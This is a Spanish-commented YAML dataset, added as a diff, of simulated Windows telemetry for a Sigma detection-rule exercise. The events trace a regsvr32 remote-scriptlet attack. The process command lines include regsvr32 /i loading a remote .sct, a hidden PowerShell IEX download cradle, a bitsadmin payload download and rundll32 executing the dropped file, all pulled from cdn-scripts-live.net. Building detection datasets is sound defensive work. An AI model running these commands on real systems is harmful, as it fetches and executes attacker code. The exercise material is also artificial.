@@ -1,0 +1,104 @@
+# Ataque 023: regsvr32 carga un scriptlet remoto (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-023-e01
+  ts: '2026-05-18T10:41:02Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6210
+  process:
+    image: C:\Windows\System32\regsvr32.exe
+    pid: 6244
+    cmdline: regsvr32.exe /s /n /u /i:http://cdn-scripts-live.net/reg/notice.sct scrobj.dll
+  integrity: Medium
+- id: ax-023-e02
+  ts: '2026-05-18T10:41:05Z'
+  type: network_connection
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  process:
+    image: C:\Windows\System32\regsvr32.exe
+    pid: 6244
+  dst:
+    ip: 185.244.31.140
+    port: 80
+    hostname: cdn-scripts-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1420
+- id: ax-023-e03
+  ts: '2026-05-18T10:41:09Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  parent:
+    image: C:\Windows\System32\regsvr32.exe
+    pid: 6244
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6301
+    cmdline: powershell.exe -nop -w hidden -c "IEX((New-Object Net.WebClient).DownloadString('http://cdn-scripts-live.net/reg/load.ps1'))"
+  integrity: Medium
+- id: ax-023-e04
+  ts: '2026-05-18T10:41:14Z'
+  type: file_create
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6301
+  file:
+    path: C:\Users\m.ferrer\AppData\Local\Temp\cache.dat
+    name: cache.dat
+  hashes:
+    sha256: 4c8f2a6e1b7d9035f2a6e1b7d9035f2a6e1b7d9035f2a6e1b7d9035f2a6e1b7d
+- id: ax-023-e05
+  ts: '2026-05-18T10:41:20Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6301
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6340
+    cmdline: cmd.exe /c bitsadmin /transfer job /download /priority foreground http://cdn-scripts-live.net/reg/payload.bin
+      C:\Users\m.ferrer\AppData\Roaming\cache.dat
+  integrity: Medium
+- id: ax-023-e06
+  ts: '2026-05-18T10:41:31Z'
+  type: network_connection
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6340
+  dst:
+    ip: 185.244.31.140
+    port: 80
+    hostname: cdn-scripts-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 40960
+- id: ax-023-e07
+  ts: '2026-05-18T10:42:05Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\m.ferrer
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6340
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 6399
+    cmdline: rundll32.exe C:\Users\m.ferrer\AppData\Roaming\cache.dat,Start
+  integrity: Medium
